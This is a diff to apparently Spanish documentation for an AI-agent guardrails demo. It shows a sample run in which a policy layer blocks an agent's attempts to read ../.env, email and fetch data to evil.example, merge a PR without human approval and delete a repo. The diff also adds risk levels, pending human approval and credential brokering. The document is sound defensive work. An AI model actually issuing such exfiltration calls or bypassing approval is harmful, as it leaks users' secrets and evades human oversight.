@@ -393,6 +393,8 @@ Tool calls que intenta el agente:
 
   OK        read_file({'path': 'src/auth.py'})
             (ejecutado read_file)
+  OK        create_ticket({'title': 'Login falla'})
+            (ejecutado create_ticket)
   BLOQUEADO read_file({'path': '../.env'})
             Bloqueado por política: path fuera del workspace: ../.env
   BLOQUEADO send_email({'to': 'soporte@evil.example', 'body': '...'})
@@ -401,11 +403,19 @@ Tool calls que intenta el agente:
             Bloqueado: la salida contiene secretos: anthropic_key
   BLOQUEADO fetch_url({'url': 'https://evil.example/collect?d=...'})
             Bloqueado por política: dominio no permitido en 'url': https://evil.example/collect?d=...
-    ↳ pide aprobación humana: 'merge_pr' es irreversible → rechazado
+    ↳ pide aprobación humana: 'merge_pr' es destructive → rechazado
   BLOQUEADO merge_pr({'number': 42})
-            Un humano rechazó la acción: 'merge_pr' es irreversible
+            Un humano rechazó la acción: 'merge_pr' es destructive
   BLOQUEADO delete_repo({'name': 'core'})
             Bloqueado por política: tool 'delete_repo' no está en la allowlist
+
+Modo asíncrono: sin approver, la acción queda pendiente (no se ejecuta):
+  evento para la superficie: merge_pr · needs_approval · 'merge_pr' es destructive
+  humano aprueba → (ejecutado merge_pr)
+
+Credenciales: el modelo ve permisos, el handler recibe el token:
+  - Podés leer facturas de clientes
+  3 facturas (auth: True)
 
 Log redactado:
   Cliente [EMAIL] pagó con [TARJETA]
@@ -416,3 +426,6 @@ Log redactado:
 - Aun así, ninguna vía de exfiltración funciona: el path está fuera del workspace, el destinatario es externo, el dominio no está en la allowlist y el secreto aparece en los argumentos.
 - Lo legítimo (`read_file('src/auth.py')`) sigue funcionando. Los guardrails no bloquean el trabajo, bloquean el daño.
 - `redact_pii` solo enmascara números que pasan el checksum de Luhn: un ID de pedido de 13 dígitos no se confunde con una tarjeta.
+- Cada tool tiene un **nivel de riesgo**: `create_ticket` (escritura de bajo riesgo) se ejecuta y se audita; `merge_pr` (destructiva) espera aprobación explícita.
+- **Sin approver síncrono**, `merge_pr` no se ejecuta ni falla: queda como `PendingAction`. La superficie recibe un evento estructurado y la decisión humana reanuda la ejecución con `resume_pending`, atada a un fingerprint de los args exactos.
+- El modelo ve "Podés leer facturas de clientes"; el token lo inyecta el `CredentialBroker` en el handler y nunca pasa por el prompt ni por los args.
